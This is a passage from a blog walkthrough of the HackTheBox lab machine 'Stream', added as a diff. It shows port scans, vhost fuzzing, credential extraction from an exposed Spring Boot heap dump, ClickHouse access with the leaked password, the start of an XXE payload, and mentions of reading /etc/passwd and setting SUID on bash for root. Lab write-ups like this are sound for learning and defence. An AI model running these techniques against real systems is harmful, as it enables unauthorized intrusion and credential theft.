@@ -1,0 +1,1060 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta name="color-scheme" content="dark">
+    <meta name="theme-color" content="#0b1114">
+    <meta name="description" content="Full walkthrough of HTB&#39;s Stream: vhost enumeration → Actuator heap dump leak → XXE file read → Kafka/ClickHouse credential reuse → /proc credential sniffing → ClickHouse file()-write to root.">
+    <!-- CSP via meta (GitHub Pages cannot send headers). No inline scripts/styles are used anywhere. -->
+    <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' https://cdn.jsdelivr.net; style-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com; font-src https://cdnjs.cloudflare.com; img-src 'self' data: https://www.hackthebox.com; connect-src 'none'; object-src 'none'; base-uri 'self'; form-action 'self'">
+    <meta name="google-site-verification" content="5OyKw1aUQ8X818R7vzp-ykhVG2Vx1iujYxZjFb8giOY" />
+    <title>HTB Season 12: Stream — Full Walkthrough - r3yshellz BLOG</title>
+    <link rel="icon" href="data:,">
+    <link rel="stylesheet" href="/css/style.css">
+    <!-- Icon font only (decorative icons are aria-hidden) -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" crossorigin="anonymous" referrerpolicy="no-referrer">
+    <script src="/js/script.js" defer></script>
+</head>
+<body class="writeup-page">
+    <a class="skip-link" href="#main">Skip to content</a>
+
+    <!-- SITE HEADER: sticky bar on mobile, fixed sidebar on desktop -->
+    <header class="site-header">
+        <a class="brand" href="/" aria-label="r3yshellz - go to homepage">
+            <img src="/img/profile.png" alt="" class="profile-pic" width="1024" height="1024" decoding="async">
+            <span class="brand-text">
+                <span class="nickname">r3yshellz</span>
+                <span class="motto">"Hunt Logic, Not Luck"</span>
+            </span>
+        </a>
+
+        <nav class="primary-nav" aria-label="Primary">
+            <a href="/" class="nav-link"><i class="fa-solid fa-house" aria-hidden="true"></i> <span>HOMEPAGE</span></a>
+            <a href="/writeups" class="nav-link" aria-current="page"><i class="fas fa-folder-open" aria-hidden="true"></i> <span>WRITEUPS</span></a>
+            <a href="/profile" class="nav-link"><i class="fas fa-user-shield" aria-hidden="true"></i> <span>PROFILE</span></a>
+        </nav>
+
+        <nav class="social-icons" aria-label="Social links">
+            <a href="https://github.com/reyluchaabiell" target="_blank" rel="noopener noreferrer" aria-label="GitHub (opens in new tab)"><i class="fab fa-github" aria-hidden="true"></i></a>
+            <a href="https://www.linkedin.com/in/reylucha-biel/" target="_blank" rel="noopener noreferrer" aria-label="LinkedIn (opens in new tab)"><i class="fab fa-linkedin" aria-hidden="true"></i></a>
+            <a href="https://www.instagram.com/reylucha_biel/" target="_blank" rel="noopener noreferrer" aria-label="Instagram (opens in new tab)"><i class="fab fa-instagram" aria-hidden="true"></i></a>
+            <a href="mailto:biellreyluchaa@gmail.com" aria-label="Send email"><i class="fas fa-envelope" aria-hidden="true"></i></a>
+        </nav>
+    </header>
+
+    <div class="page">
+        <main id="main" tabindex="-1">
+            <div class="content-inner">
+                <header class="writeup-hero">
+    <div class="hero-main">
+        <div class="hero-meta">
+            <span class="category-badge">BOOT2ROOT</span>
+            <span class="date-text"><i class="fas fa-calendar-alt" aria-hidden="true"></i> <time datetime="2026-12-04">4 Des 2026</time></span>
+        </div>
+        <h1 class="hero-title glitch">HTB Season 12: Stream — Full Walkthrough</h1>
+        
+        <ul class="tag-list" aria-label="Tags">
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> htb</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> boot2root</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> linux</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> xxe</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> clickhouse</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> kafka</li>
+            
+            <li class="tag-badge"><i class="fas fa-hashtag" aria-hidden="true"></i> spring-boot</li>
+            
+        </ul>
+        
+    </div>
+
+    
+    <div class="hero-icon-wrap">
+        <img src="/img/stream/stream.webp" alt="" class="writeup-header-icon" width="60" height="60" decoding="async">
+    </div>
+    
+</header>
+
+
+<aside class="tldr-box" aria-labelledby="tldr-title">
+    <h2 id="tldr-title"><i class="fas fa-bolt" aria-hidden="true"></i> TL;DR (Executive Summary)</h2>
+    <p>A black-box Linux box where a leaked Spring Boot heap dump, an XXE bug in an airline data-ingest pipeline, and a sloppy root-owned cleanup script chain together into full root.</p>
+</aside>
+
+
+<!-- WRAPPER UTAMA: KONTEN DI KIRI, STRIP TOC DI KANAN SESUAI LINGKARAN MERAH -->
+<div class="writeup-layout-wrapper">
+    <main class="writeup-main-column">
+        <article class="writeup-content prose">
+            <table>
+<thead>
+<tr>
+<th>Field</th>
+<th>Detail</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>Author</strong></td>
+<td>r3yshellz</td>
+</tr>
+<tr>
+<td><strong>Platform / Difficulty</strong></td>
+<td>HackTheBox Machine — Medium (845 XP) — Linux</td>
+</tr>
+<tr>
+<td><strong>Machine Author</strong></td>
+<td>7u9y</td>
+</tr>
+<tr>
+<td><strong>Core Techniques</strong></td>
+<td>Vhost Enumeration · Spring Boot Actuator Heap Dump Leak · XXE Injection · Kafka/ClickHouse Credential Reuse · <code>/proc</code> Credential Sniffing (CWE-214) · ClickHouse <code>file()</code> Write Primitive → Root</td>
+</tr>
+</tbody>
+</table>
+<h3>Attack Chain Overview</h3>
+<pre><code class="language-mermaid">graph LR
+    A[Nmap: 22 / 80 / 8081 / 44973] --&gt; B[Vhost &amp; Content Discovery&lt;br/&gt;api. / db. subdomains]
+    B --&gt; C[Actuator /heapdump leak&lt;br/&gt;svc_events creds]
+    C --&gt; D[ClickHouse HTTP access&lt;br/&gt;as svc_events]
+    D --&gt; E[XXE in AIDX ingest&lt;br/&gt;read /etc/passwd + Kafka config]
+    E --&gt; F[Kafka SASL creds&lt;br/&gt;svc-infra]
+    F --&gt; G[SSH foothold&lt;br/&gt;as svc-infra]
+    G --&gt; H[&quot;/proc sniff: DLQ drainer leaks&lt;br/&gt;ClickHouse default password&quot;]
+    H --&gt; I[ClickHouse file-write&lt;br/&gt;overwrites root-run formatter]
+    I --&gt; J[SUID /bin/bash&lt;br/&gt;via root timer]
+    J --&gt; K[Root shell]
+</code></pre>
+<h3><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 6h16M4 12h12M4 18h16"/></svg> Simple Explanation</h3>
+<p>Picture an airport's back-office data pipeline: a public-facing API accepts flight-update messages, forwards them to a message queue, and a background &quot;cleanup crew&quot; quietly deals with any message that doesn't parse correctly. Stream breaks at almost every link in that chain. A debugging endpoint left wide open on the web app hands over a slice of the server's memory — and buried inside it, a database password. That password opens a side door into the message pipeline, which turns out to happily follow instructions hidden inside what should be plain data, letting us read files straight off the server. One of those files hands us SSH access. Once inside, we notice the &quot;cleanup crew&quot; runs as root and blindly trusts a file we're allowed to overwrite — we just need its database password, which we catch by watching the process list for a split second while it flashes by in plain text. From there, it's a short hop to a root shell.</p>
+<hr>
+<h2>1. Challenge Description</h2>
+<p><strong>Machine Information</strong></p>
+<p>This is a fully black-box HackTheBox Boot2Root machine. No scenario text, story, or challenge files are handed out beyond the machine card itself (name, OS, difficulty, and point value listed in the header table above) — the only starting point is the target IP.</p>
+<p><strong>Initial access info:</strong></p>
+<table>
+<thead>
+<tr>
+<th>Component</th>
+<th>Detail</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Target</td>
+<td><code>10.129.247.123</code> (Stream, HTB)</td>
+</tr>
+<tr>
+<td>Initial Information</td>
+<td>None — no credentials or files are provided up front</td>
+</tr>
+<tr>
+<td>Note</td>
+<td>No challenge files or starting credentials were given, just the target IP. This is standard for an HTB boot2root box and mirrors a real-world black-box pentest.</td>
+</tr>
+</tbody>
+</table>
+<h2>2. Concepts You Need to Understand</h2>
+<ul>
+<li><strong>Virtual Hosting / Subdomain Enumeration:</strong> One web server can quietly host several different &quot;sites,&quot; each tied to a different hostname (e.g. <code>api.example.com</code> vs <code>db.example.com</code>). If you only ever visit it by IP, you miss everything that isn't the default site — you have to guess hostnames to find the rest.</li>
+<li><strong>Spring Boot Actuator &amp; Heap Dump:</strong> Actuator is a set of built-in monitoring endpoints for Spring Boot applications. <code>/actuator/heapdump</code> dumps a snapshot of the entire JVM memory at that instant — including, often, database credentials, session tokens, and other secrets the application was holding in memory.</li>
+<li><strong>XML External Entity (XXE) Injection:</strong> Happens when an XML parser is configured to resolve external entities (<code>&lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;</code>). A message that looks like ordinary data can instruct the parser to read arbitrary files from disk and echo their contents back.</li>
+<li><strong>Dead Letter Queue (DLQ):</strong> A common messaging pattern where any message that fails processing (e.g. malformed XML) gets routed to a separate &quot;reject&quot; topic instead of being dropped, so it can be inspected or retried later — often by a separate, privileged &quot;cleanup&quot; process.</li>
+<li><strong><code>/proc/&lt;PID&gt;/cmdline</code> Exposure (CWE-214):</strong> On Linux, the full command line — including any arguments — used to start a process is visible to any local user via <code>/proc/&lt;PID&gt;/cmdline</code>, for as long as that process is running. Passing a secret as a <code>--password</code> CLI flag means it's briefly readable by anyone on the box.</li>
+<li><strong>ClickHouse <code>file()</code> Table Function:</strong> ClickHouse can read and write files on disk relative to its configured <code>user_files</code> directory using the <code>file()</code> function — a legitimate feature that becomes dangerous if that directory also happens to be a path some other privileged process trusts and executes.</li>
+<li><strong>SUID Binaries:</strong> A SUID bit on an executable makes it run with the file owner's privileges rather than the caller's. <code>chmod u+s /bin/bash</code> turns <code>bash -p</code> into an instant root shell for anyone who can run it.</li>
+</ul>
+<h2>3. Reconstructing the Thought Process (Recon &amp; Analysis)</h2>
+<p><strong>What I saw first:</strong> A single IP with no other hints — a completely black-box Linux target.</p>
+<p><strong>Initial hypothesis:</strong> Start with a full TCP port scan to map the attack surface, then dig into whatever web services turn up, since HTTP almost always hides the largest surface area on a box like this.</p>
+<p><strong>Why this hypothesis made sense:</strong> With zero information given up front, broad reconnaissance has to come before any targeted testing — there's nothing to target yet.</p>
+<h4>Step 1 — Reconnaissance</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Map out the network layout of the target.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<pre><code class="language-bash">$ sudo nmap -sS -Pn -p- -T4 &lt;TARGET-IP&gt;
+</code></pre>
+<ul>
+<li>Fast full-port sweep across all 65535 TCP ports.</li>
+</ul>
+<pre><code class="language-bash">$ sudo nmap -A -T4 -p 22,80,8081,44973 &lt;TARGET-IP&gt;
+</code></pre>
+<ul>
+<li>Service/version and script scan against only the ports found open above.</li>
+</ul>
+<blockquote>
+<p>Adding the discovered hostname to <code>/etc/hosts</code></p>
+</blockquote>
+<pre><code class="language-bash">$ echo '&lt;TARGET-IP&gt; api.htb-airport.htb htb-airport.htb' | sudo tee -a /etc/hosts
+10.129.247.123 api.htb-airport.htb
+
+$ ping -c 4 api.htb-airport.htb
+PING api.htb-airport.htb (10.129.247.123) 56(84) bytes of data.
+64 bytes from api.htb-airport.htb (10.129.247.123): icmp_seq=1 ttl=63 time=233 ms
+64 bytes from api.htb-airport.htb (10.129.247.123): icmp_seq=2 ttl=63 time=232 ms
+64 bytes from api.htb-airport.htb (10.129.247.123): icmp_seq=3 ttl=63 time=232 ms
+64 bytes from api.htb-airport.htb (10.129.247.123): icmp_seq=4 ttl=63 time=232 ms
+
+--- api.htb-airport.htb ping statistics ---
+4 packets transmitted, 4 received, 0% packet loss, time 3003ms
+rtt min/avg/max/mdev = 232.219/232.503/233.001/0.302 ms
+</code></pre>
+<ul>
+<li>Makes the vhost reachable from our box.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-04 06:53 +0000
+Nmap scan report for 10.129.247.123 (10.129.247.123)
+Host is up (0.23s latency).
+Not shown: 65531 closed tcp ports (reset)
+PORT      STATE SERVICE
+22/tcp    open  ssh
+80/tcp    open  http
+8081/tcp  open  blackice-icecap
+44973/tcp open  unknown
+
+Nmap done: 1 IP address (1 host up) scanned in 273.01 seconds
+</code></pre>
+<pre><code class="language-text">Starting Nmap 7.99 ( https://nmap.org ) at 2026-12-04 07:02 +0000
+Nmap scan report for 10.129.247.123 (10.129.247.123)
+Host is up (0.23s latency).
+
+PORT      STATE SERVICE    VERSION
+22/tcp    open  ssh        OpenSSH 9.6p1 Ubuntu 3ubuntu13.19 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 0c:4b:d2:76:ab:10:06:92:05:dc:f7:55:94:7f:18:df (ECDSA)
+|_  256 2d:6d:4a:4c:ee:2e:11:b6:c8:90:e6:83:e9:df:38:b0 (ED25519)
+80/tcp    open  http       nginx 1.24.0 (Ubuntu)
+|_http-server-header: nginx/1.24.0 (Ubuntu)
+|_http-title: Did not follow redirect to http://api.htb-airport.htb/
+8081/tcp  open  http       Uvicorn
+|_http-server-header: uvicorn
+|_http-title: Site doesn't have a title (application/json).
+44973/tcp open  tcpwrapped
+Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port
+Network Distance: 2 hops
+
+Nmap done: 1 IP address (1 host up) scanned in 21.61 seconds
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p>Four ports are open — here's the priority order for the next step:</p>
+<ul>
+<li><strong>Port 22 — SSH (OpenSSH 9.6p1 Ubuntu):</strong> Modern OpenSSH version, so an SSH-specific exploit is unlikely; the version string does help fingerprint the OS (points to Ubuntu 24.04) and confirms this is a credential-reuse target, not a vulnerable-daemon target. <em>(MITRE ATT&amp;CK T1021.004 — Remote Services: SSH)</em></li>
+<li><strong>Port 80 — HTTP (nginx 1.24.0):</strong> The key signal is <code>&quot;Did not follow redirect to http://api.htb-airport.htb/&quot;</code> — nginx is doing name-based virtual hosting and redirecting the bare IP to a vhost we don't yet have in <code>/etc/hosts</code>. That strongly implies there are more subdomains to find. <em>(OWASP WSTG-INFO-05 — Subdomain Enumeration; MITRE ATT&amp;CK T1590.002)</em></li>
+<li><strong>Port 8081 — HTTP (Uvicorn):</strong> <code>application/json</code> with no title is the classic signature of a Python ASGI service (FastAPI/Uvicorn) exposed directly to the internet rather than sitting behind nginx — a likely place to find an OpenAPI spec and raw API endpoints. <em>(OWASP API Security Top 10; MITRE ATT&amp;CK T1190 — Exploit Public-Facing Application)</em></li>
+<li><strong>Port 44973 — tcpwrapped:</strong> Accepts the TCP handshake but closes on every protocol probe Nmap tries. Could be a custom internal service, a firewall doing stateful inspection, or simply a dead end. Low priority — noted and parked rather than chased immediately. <em>(PTES — Information Gathering: Network Enumeration)</em></li>
+</ul>
+<blockquote>
+<p>💡 <strong>Insight:</strong> An nginx redirect to a hostname you haven't added to <code>/etc/hosts</code> yet is one of the most reliable &quot;there's more here&quot; signals in a black-box web assessment.</p>
+</blockquote>
+<h4>Step 2 — Virtual Host Discovery &amp; Web Enumeration</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Find the vhosts nginx is serving and map out what's running behind them.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<pre><code class="language-bash">$ curl -s http://api.htb-airport.htb
+$ curl -s http://api.htb-airport.htb:8081
+</code></pre>
+<ul>
+<li>Checked the response on the new vhost — no HTML UI at all, just raw JSON.</li>
+</ul>
+<pre><code class="language-bash">$ curl -s -o /dev/null -w '%{size_download}\n' \
+  -H 'Host: acak-tidak-ada.htb-airport.htb' http://htb-airport.htb/
+178
+</code></pre>
+<ul>
+<li>Calibrated a baseline response size for a non-existent vhost, to filter noise out of <code>ffuf</code>.</li>
+</ul>
+<pre><code class="language-bash">$ ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt \
+  -u http://htb-airport.htb -H &quot;Host: FUZZ.htb-airport.htb&quot; -fs 178 -c
+</code></pre>
+<ul>
+<li>Fuzzed for additional subdomains using the baseline size as a filter.</li>
+</ul>
+<pre><code class="language-bash">$ curl -s http://$TARGET:8081/openapi.json | python3 -m json.tool
+$ curl -s http://$TARGET:8081/health
+$ curl -s -i http://$TARGET:8081/feeds/aidx
+$ curl -s -i 'http://db.htb-airport.htb/?query=SELECT%201'
+$ curl -s http://api.htb-airport.htb/status
+</code></pre>
+<ul>
+<li>Mapped out the application surface using everything discovered so far.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">{&quot;service&quot;:&quot;terminal-edge-gateway&quot;,&quot;status&quot;:&quot;operational&quot;,&quot;version&quot;:&quot;1.0.0&quot;,&quot;node&quot;:&quot;tg-edge-01&quot;,&quot;region&quot;:&quot;eu-central-1&quot;,&quot;uptime&quot;:&quot;0d 1h 10m 20s&quot;,&quot;upstreams&quot;:{&quot;flight-data-service&quot;:&quot;UP&quot;,&quot;boarding-control&quot;:&quot;UP&quot;,&quot;gate-assignment&quot;:&quot;UP&quot;,&quot;passenger-manifest&quot;:&quot;UP&quot;},&quot;message&quot;:&quot;All terminal gateway systems are operational.&quot;,&quot;timestamp&quot;:&quot;2026-12-04T07:38:16.590370125Z&quot;}
+</code></pre>
+<ul>
+<li><code>api.htb-airport.htb/status</code> is a <strong>gateway</strong> fronting four named upstreams — worth fuzzing for proxied paths later.</li>
+</ul>
+<pre><code class="language-text">{&quot;service&quot;:&quot;AIDX flight-leg ingest&quot;,&quot;what&quot;:&quot;Accepts AIDX XML for processing&quot;,&quot;how&quot;:{&quot;method&quot;:&quot;POST&quot;,&quot;path&quot;:&quot;/feeds/aidx&quot;,&quot;content_type&quot;:&quot;application/xml&quot;,&quot;max_bytes&quot;:262144},&quot;required_elements&quot;:[&quot;IATA_AIDX_FlightLegNotifRQ&quot;,&quot;Originator&quot;,&quot;FlightLeg&quot;,&quot;LegIdentifier&quot;],&quot;note&quot;:&quot;Ingest does not parse. Full validation happens downstream.&quot;,&quot;health&quot;:&quot;GET /health&quot;}
+</code></pre>
+<ul>
+<li>Port 8081 is an <strong>AIDX flight-leg ingest</strong> service. The note <em>&quot;Ingest does not parse. Full validation happens downstream&quot;</em> is the standout detail — a classic <strong>parser-differential</strong> setup. If the service accepting the message doesn't validate it, but something downstream does, that downstream parser is a candidate for XXE, entity-expansion DoS, or validation bypass.</li>
+</ul>
+<pre><code class="language-text">        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://htb-airport.htb
+ :: Wordlist         : FUZZ: subdomains-top1million-5000.txt
+ :: Header           : Host: FUZZ.htb-airport.htb
+ :: Filter           : Response size: 178
+________________________________________________
+
+api                     [Status: 200, Size: 362, Words: 9, Lines: 1, Duration: 240ms]
+db                      [Status: 200, Size: 4, Words: 1, Lines: 2, Duration: 237ms]
+:: Progress: [4989/4989] :: Job [1/1] :: 171 req/sec :: Duration: [0:00:30] :: Errors: 0 ::
+</code></pre>
+<ul>
+<li>A second subdomain, <strong><code>db</code></strong>, turns up.</li>
+</ul>
+<pre><code class="language-bash">$ echo '&lt;TARGET-IP&gt; db.htb-airport.htb' | sudo tee -a /etc/hosts
+</code></pre>
+<ul>
+<li>Added the new vhost to <code>/etc/hosts</code> as well.</li>
+</ul>
+<pre><code class="language-text">HTTP/1.1 401 Unauthorized
+Server: nginx/1.24.0 (Ubuntu)
+X-ClickHouse-Server-Display-Name: stream
+X-ClickHouse-Exception-Code: 194
+WWW-Authenticate: Basic realm=&quot;ClickHouse server HTTP API&quot;
+
+Code: 194. DB::Exception: default: Authentication failed: password is incorrect, or there is no user with such name
+...
+The password for default user is typically located at /etc/clickhouse-server/users.d/default-password.xml
+</code></pre>
+<ul>
+<li><code>db.htb-airport.htb</code> is a <strong>ClickHouse HTTP interface</strong> guarded by Basic Auth — the error even helpfully names the config path where the password normally lives.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p>Port 8081 runs a FastAPI/Uvicorn ingest service that accepts AIDX flight-update XML at <code>/feeds/aidx</code> (capped at 256 KB), pushes it onto a <code>aidx.flightleg.raw.v1</code> topic, and explicitly admits that <em>validation happens downstream</em> — a strong hint at an XXE or parser-differential bug further down the pipeline. Meanwhile, <code>db.htb-airport.htb</code> fronts a ClickHouse server (<code>X-ClickHouse-Server-Display-Name: stream</code>) behind HTTP Basic Auth, for which we don't yet have valid credentials.</p>
+<h4>Step 3 — Content Discovery</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Find any admin/debug endpoints leaking on the Spring Boot <code>api</code> vhost.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<pre><code class="language-bash">$ ffuf -w /usr/share/seclists/Discovery/Web-Content/raft-medium-words.txt \
+  -u http://api.htb-airport.htb/FUZZ -mc all -fc 404 -c
+</code></pre>
+<ul>
+<li>Directory/content discovery on the <code>api</code> vhost.</li>
+</ul>
+<pre><code class="language-bash">$ curl -si http://api.htb-airport.htb/actuator
+</code></pre>
+<ul>
+<li>Checked the contents of the newly found endpoint.</li>
+</ul>
+<blockquote>
+<p>Downloading the heap dump and grepping it for secrets</p>
+</blockquote>
+<pre><code class="language-bash">$ mkdir -p loot
+$ curl -sS -D loot/heapdump.headers -o loot/heapdump.bin \
+  http://api.htb-airport.htb/actuator/heapdump
+$ file loot/heapdump.bin
+$ strings -n 8 loot/heapdump.bin &gt; loot/heap-strings.txt
+$ grep -nE -C3 'setJdbcUrl|setUsername|setPassword|jdbc:|svc_' loot/heap-strings.txt
+</code></pre>
+<ul>
+<li>Downloaded the heap dump, extracted printable strings, and filtered for anything credential-shaped.</li>
+</ul>
+<pre><code class="language-bash">$ curl -sS --user 'svc_events:&lt;redacted&gt;' \
+  --data-binary 'SELECT currentUser(), version()' http://db.htb-airport.htb/
+$ CH() { curl -sS --user 'svc_events:&lt;redacted&gt;' --data-binary &quot;$1&quot; http://db.htb-airport.htb/; }
+
+CH 'SHOW DATABASES'
+CH 'SHOW TABLES FROM partner_feed'
+CH 'SHOW GRANTS'
+CH 'SHOW CREATE TABLE partner_feed.flightleg_raw_kafka'
+CH 'SHOW CREATE TABLE partner_feed.flightleg_json_kafka'
+</code></pre>
+<ul>
+<li>Validated the leaked credential against the ClickHouse endpoint that previously returned <code>401 Unauthorized</code>.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text"> :: Wordlist         : FUZZ: raft-medium-words.txt
+ :: Filter           : Response status: 404
+________________________________________________
+
+error                   [Status: 500, Size: 68, Words: 1, Lines: 1, Duration: 251ms]
+status                  [Status: 200, Size: 362, Words: 9, Lines: 1, Duration: 236ms]
+health                  [Status: 200, Size: 15, Words: 1, Lines: 1, Duration: 320ms]
+actuator                [Status: 200, Size: 169, Words: 1, Lines: 1, Duration: 234ms]
+:: Progress: [63088/63088] :: Job [1/1] :: 169 req/sec :: Duration: [0:07:07] :: Errors: 0 ::
+</code></pre>
+<ul>
+<li><code>/actuator</code> is a new, very promising hit.</li>
+</ul>
+<pre><code class="language-text">HTTP/1.1 200
+Content-Type: application/vnd.spring-boot.actuator.v3+json
+
+{&quot;_links&quot;:{&quot;self&quot;:{&quot;href&quot;:&quot;http://api.htb-airport.htb/actuator&quot;,&quot;templated&quot;:false},&quot;heapdump&quot;:{&quot;href&quot;:&quot;http://api.htb-airport.htb/actuator/heapdump&quot;,&quot;templated&quot;:false}}}
+</code></pre>
+<ul>
+<li>Confirms a <strong>live, unauthenticated <code>/actuator/heapdump</code> endpoint</strong>.</li>
+</ul>
+<pre><code class="language-text">loot/heapdump.bin: Java HPROF dump, created Fri Dec 4 08:52:53 2026
+[...]
+112644:svc_events
+[...]
+216715:setJdbcUrl
+[...]
+234068:svc_events!
+234069:jdbc:h2:mem:terminaldb;MODE=PostgreSQL;DB_CLOSE_DELAY=-1!
+234070-com.htb.terminal.config.DataSourceConfig!
+[...]
+260206-java/lang/Object
+260207-com/zaxxer/hikari/HikariConfig
+260208-(com/htb/terminal/config/DataSourceConfig
+260209:8jdbc:h2:mem:terminaldb;MODE=PostgreSQL;DB_CLOSE_DELAY=-1
+260210:setJdbcUrl
+260212:svc_events
+260213:setUsername
+260214-&lt;redacted&gt;
+260215:setPassword
+260216-terminal-edge-pool
+[...]
+[+ a large amount of unrelated Spring/Hibernate/H2 class-metadata noise, omitted]
+</code></pre>
+<ul>
+<li>A <strong>135+ MB heap dump</strong> of noisy JVM internals, but filtering for credential-shaped keywords pays off immediately: a HikariCP connection pool (<code>com.htb.terminal.config.DataSourceConfig</code>) is holding the username <strong><code>svc_events</code></strong> and an adjacent password right next to <code>setUsername</code>/<code>setPassword</code> calls.</li>
+</ul>
+<pre><code class="language-text">svc_events      26.8.1.1746
+
+partner_feed
+flightleg_json
+flightleg_json_kafka
+flightleg_json_mv
+flightleg_raw
+flightleg_raw_kafka
+flightleg_raw_mv
+GRANT SELECT, INSERT ON partner_feed.* TO svc_events
+CREATE TABLE partner_feed.flightleg_raw_kafka (`raw` String) ENGINE = Kafka
+  SETTINGS kafka_broker_list = 'localhost:9092', kafka_topic_list = 'aidx.flightleg.raw.v1', ...
+CREATE TABLE partner_feed.flightleg_json_kafka (`raw` String) ENGINE = Kafka
+  SETTINGS kafka_broker_list = 'localhost:9092', kafka_topic_list = 'aidx.flightleg.json.v1', ...
+</code></pre>
+<ul>
+<li>The credential works. ClickHouse confirms the version, the <code>partner_feed</code> database, and — critically — that the <code>flightleg_raw_kafka</code> / <code>flightleg_json_kafka</code> tables are <strong>Kafka engine tables</strong> reading straight from the raw/JSON topics behind the AIDX ingest service. This means we now have a way to peek at whatever the downstream parser produces.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p><code>/actuator/heapdump</code> is a snapshot of the entire JVM heap at the moment it's requested — any object still in memory, including open database connections and the credentials that built them, is fair game. The fact that it's reachable without authentication means a Spring Boot application exposed a debugging endpoint that should never ship to production, and it cost us a working ClickHouse credential for free.</p>
+<h2>4. Exploitation / Solution</h2>
+<h4>Step 4 — XXE Injection: File Read via the Downstream XML Parser</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Turn the &quot;validation happens downstream&quot; hint from Step 2 into an arbitrary file-read primitive.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<blockquote>
+<p>A benign marker, sent first to confirm the ingest → Kafka → ClickHouse pipeline is actually wired together</p>
+</blockquote>
+<pre><code class="language-bash">$ mkdir -p exploits
+$ cat &gt; exploits/aidx-marker.xml &lt;&lt;'EOF'
+&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;IATA_AIDX_FlightLegNotifRQ Version=&quot;22.1&quot; TransactionIdentifier=&quot;marker-001&quot;&gt;
+&lt;Originator CompanyShortName=&quot;HTB&quot; Code=&quot;LH&quot;/&gt;
+&lt;FlightLeg&gt;&lt;LegIdentifier&gt;
+&lt;Airline CodeContext=&quot;3&quot;&gt;LH&lt;/Airline&gt;&lt;FlightNumber&gt;999&lt;/FlightNumber&gt;
